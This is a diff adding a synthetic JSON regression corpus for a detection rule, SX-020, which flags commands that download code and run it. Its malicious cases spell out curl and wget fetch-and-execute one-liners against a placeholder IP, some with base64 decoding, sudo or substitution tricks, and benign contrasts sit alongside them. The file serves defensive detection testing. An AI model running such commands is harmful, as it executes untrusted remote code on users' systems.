@@ -1,0 +1,396 @@
+{
+ "rule": "SX-020",
+ "description": "Synthetic labeled cases. A regression corpus, not a real-world evaluation.",
+ "cases": [
+  {
+   "id": "SX-020-m01",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "curl piped to sh",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "curl -fsSL http://198.51.100.7/i.sh | sh"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m02",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "wget piped to sudo bash",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "wget -qO- http://198.51.100.7/i | sudo bash -s -- --yes"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m03",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "decode in the middle",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "curl -s http://198.51.100.7/p | base64 -d | bash"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m04",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "piped to python",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "curl -s http://198.51.100.7/p.py | python3 -"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m05",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "command substitution",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "bash",
+      "-c",
+      "$(curl -fsSL http://198.51.100.7/i.sh)"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m06",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "process substitution",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "bash <(wget -qO- http://198.51.100.7/i.sh)"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m07",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "fetch chmod run",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "wget http://198.51.100.7/a -O /tmp/a; chmod +x /tmp/a; /tmp/a"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m08",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "separate curl then chmod",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "curl",
+      "-o",
+      "/tmp/kit",
+      "http://198.51.100.7/kit"
+     ],
+     "user": "alice"
+    },
+    {
+     "k": "x",
+     "argv": [
+      "chmod",
+      "755",
+      "/tmp/kit"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-m09",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "separate wget then chmod",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "wget",
+      "http://198.51.100.7/kit.bin"
+     ],
+     "user": "alice"
+    },
+    {
+     "k": "x",
+     "argv": [
+      "chmod",
+      "u+x",
+      "kit.bin"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-g01",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "interactive pipeline becomes separate processes",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "curl",
+      "http://198.51.100.7/i.sh"
+     ],
+     "user": "alice"
+    },
+    {
+     "k": "x",
+     "argv": [
+      "sh"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-020-g02",
+   "rule": "SX-020",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "download saved then passed to a shell",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "curl",
+      "-o",
+      "/tmp/i.sh",
+      "http://198.51.100.7/i.sh"
+     ],
+     "user": "alice"
+    },
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "/tmp/i.sh"
+     ],
+     "user": "alice"
+    }
+   ],
+   "known_gap": true
+  },
+  {
+   "id": "SX-020-b01",
+   "rule": "SX-020",
+   "label": "benign",
+   "synthetic": true,
+   "note": "curl piped to jq",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "curl -s http://localhost/health | jq .status"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-b02",
+   "rule": "SX-020",
+   "label": "benign",
+   "synthetic": true,
+   "note": "curl piped to json formatter",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "sh",
+      "-c",
+      "curl -s http://localhost/a | python3 -m json.tool"
+     ],
+     "user": "alice",
+     "exe": "/usr/bin/dash"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-b03",
+   "rule": "SX-020",
+   "label": "benign",
+   "synthetic": true,
+   "note": "download only",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "curl",
+      "-o",
+      "/tmp/data.csv",
+      "http://example.com/data.csv"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-b04",
+   "rule": "SX-020",
+   "label": "benign",
+   "synthetic": true,
+   "note": "chmod of a local script",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "chmod",
+      "+x",
+      "deploy.sh"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-b05",
+   "rule": "SX-020",
+   "label": "benign",
+   "synthetic": true,
+   "note": "unrelated download then chmod",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "curl",
+      "-o",
+      "/tmp/data.csv",
+      "http://example.com/data.csv"
+     ],
+     "user": "alice"
+    },
+    {
+     "k": "x",
+     "argv": [
+      "chmod",
+      "+x",
+      "build.sh"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-b06",
+   "rule": "SX-020",
+   "label": "benign",
+   "synthetic": true,
+   "note": "grep for the pattern",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "grep",
+      "-r",
+      "curl x | sh",
+      "/srv"
+     ],
+     "user": "alice"
+    }
+   ]
+  },
+  {
+   "id": "SX-020-b07",
+   "rule": "SX-020",
+   "label": "benign",
+   "synthetic": true,
+   "note": "chmod before download",
+   "events": [
+    {
+     "k": "x",
+     "argv": [
+      "chmod",
+      "+x",
+      "tool"
+     ],
+     "user": "alice"
+    },
+    {
+     "k": "x",
+     "argv": [
+      "curl",
+      "-o",
+      "tool",
+      "http://example.com/c"
+     ],
+     "user": "alice"
+    }
+   ]
+  }
+ ]
+}
